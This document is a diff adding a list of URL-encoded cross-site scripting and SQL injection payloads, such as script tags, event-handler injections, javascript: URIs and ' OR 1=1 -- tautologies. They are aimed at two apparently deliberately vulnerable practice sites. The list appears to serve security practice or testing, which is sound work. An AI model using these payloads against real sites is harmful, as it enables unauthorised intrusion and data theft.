@@ -1,0 +1,129 @@
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+Payload: <script>alert('XSS')</script>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%22%3E%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+Payload: "><script>alert('XSS')</script>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cimg+src%3Dx+onerror%3Dalert%28%27XSS%27%29%3E
+Payload: <img src=x onerror=alert('XSS')>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%22%3E%3Cimg+src%3Dx+onerror%3Dalert%28%27XSS%27%29%3E
+Payload: "><img src=x onerror=alert('XSS')>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Csvg%2Fonload%3Dalert%28%27XSS%27%29%3E
+Payload: <svg/onload=alert('XSS')>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%2522%253E%253Csvg%252Fonload%253Dalert%28%27XSS%27%29%253E%253C%252Fsvg%253E
+Payload: %22%3E%3Csvg%2Fonload%3Dalert('XSS')%3E%3C%2Fsvg%3E
+---
+URL: https://xss-game.appspot.com/level1/frame?query=javascript%3Aalert%28%27XSS%27%29
+Payload: javascript:alert('XSS')
+---
+URL: https://xss-game.appspot.com/level1/frame?query=data%3Atext%2Fhtml%3Bbase64%2CPHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4%3D
+Payload: data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cdetails%2Fopen%2Fontoggle%3Dalert%28%27XSS%27%29%3E
+Payload: <details/open/ontoggle=alert('XSS')>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cmarquee+onstart%3Dalert%28%27XSS%27%29%3EXSS%3C%2Fmarquee%3E
+Payload: <marquee onstart=alert('XSS')>XSS</marquee>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cbody+onload%3Dalert%28%27XSS%27%29%3E
+Payload: <body onload=alert('XSS')>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Ciframe+src%3D%22javascript%3Aalert%28%27XSS%27%29%3B%22%3E%3C%2Fiframe%3E
+Payload: <iframe src="javascript:alert('XSS');"></iframe>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cobject+data%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E%3C%2Fobject%3E
+Payload: <object data="javascript:alert('XSS')"></object>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cembed+src%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E%3C%2Fembed%3E
+Payload: <embed src="javascript:alert('XSS')"></embed>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Ca+href%3D%22javascript%3Aalert%28%27XSS%27%29%22%3EClick+me%3C%2Fa%3E
+Payload: <a href="javascript:alert('XSS')">Click me</a>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%27+OR+%271%27%3D%271
+Payload: ' OR '1'='1
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%27%27+OR+%271%27%3D%271
+Payload: '' OR '1'='1
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%27+OR+1%3D1+--
+Payload: ' OR 1=1 --
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%22+OR+%22%22%3D%22
+Payload: " OR ""="
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%22+OR+1%3D1+--
+Payload: " OR 1=1 --
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3C%2Ftitle%3E%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E
+Payload: </title><script>alert("XSS")</script>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Ctextarea%3E%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%3C%2Ftextarea%3E
+Payload: <textarea><script>alert("XSS")</script></textarea>
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cinput+type%3D%22text%22+value%3D%22%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E%22%3E
+Payload: <input type="text" value="<script>alert('XSS')</script>">
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cimg+src%3D%22https%3A%2F%2Fexample.com%2Fimage.jpg%22+onerror%3D%22alert%28%27XSS+triggered+by+onerror%27%29%3B%22%3E
+Payload: <img src="https://example.com/image.jpg" onerror="alert('XSS triggered by onerror');">
+---
+URL: https://xss-game.appspot.com/level1/frame?query=%3Cstyle%3E%40keyframes+x%7B%7D%3C%2Fstyle%3E%3Cdiv+style%3D%22animation-name%3Ax%22+onanimationstart%3D%22alert%28%27XSS+via+CSS+animation%27%29%22%3E%3C%2Fdiv%3E
+Payload: <style>@keyframes x{}</style><div style="animation-name:x" onanimationstart="alert('XSS via CSS animation')"></div>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+Payload: <script>alert('XSS')</script>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+Payload: "><script>alert('XSS')</script>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%28%27XSS%27%29%3E
+Payload: <img src=x onerror=alert('XSS')>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cimg+src%3Dx+onerror%3Dalert%28%27XSS%27%29%3E
+Payload: "><img src=x onerror=alert('XSS')>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Csvg%2Fonload%3Dalert%28%27XSS%27%29%3E
+Payload: <svg/onload=alert('XSS')>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%2522%253E%253Csvg%252Fonload%253Dalert%28%27XSS%27%29%253E%253C%252Fsvg%253E
+Payload: %22%3E%3Csvg%2Fonload%3Dalert('XSS')%3E%3C%2Fsvg%3E
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cdetails%2Fopen%2Fontoggle%3Dalert%28%27XSS%27%29%3E
+Payload: <details/open/ontoggle=alert('XSS')>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cmarquee+onstart%3Dalert%28%27XSS%27%29%3EXSS%3C%2Fmarquee%3E
+Payload: <marquee onstart=alert('XSS')>XSS</marquee>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cbody+onload%3Dalert%28%27XSS%27%29%3E
+Payload: <body onload=alert('XSS')>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Ciframe+src%3D%22javascript%3Aalert%28%27XSS%27%29%3B%22%3E%3C%2Fiframe%3E
+Payload: <iframe src="javascript:alert('XSS');"></iframe>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cobject+data%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E%3C%2Fobject%3E
+Payload: <object data="javascript:alert('XSS')"></object>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cembed+src%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E%3C%2Fembed%3E
+Payload: <embed src="javascript:alert('XSS')"></embed>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Ca+href%3D%22javascript%3Aalert%28%27XSS%27%29%22%3EClick+me%3C%2Fa%3E
+Payload: <a href="javascript:alert('XSS')">Click me</a>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1+--
+Payload: ' OR 1=1 --
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%22+OR+1%3D1+--
+Payload: " OR 1=1 --
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3C%2Ftitle%3E%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E
+Payload: </title><script>alert("XSS")</script>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Ctextarea%3E%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%3C%2Ftextarea%3E
+Payload: <textarea><script>alert("XSS")</script></textarea>
+---
+URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cinput+type%3D%22text%22+value%3D%22%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E%22%3E
+Payload: <input type="text" value="<script>alert('XSS')</script>">
+---
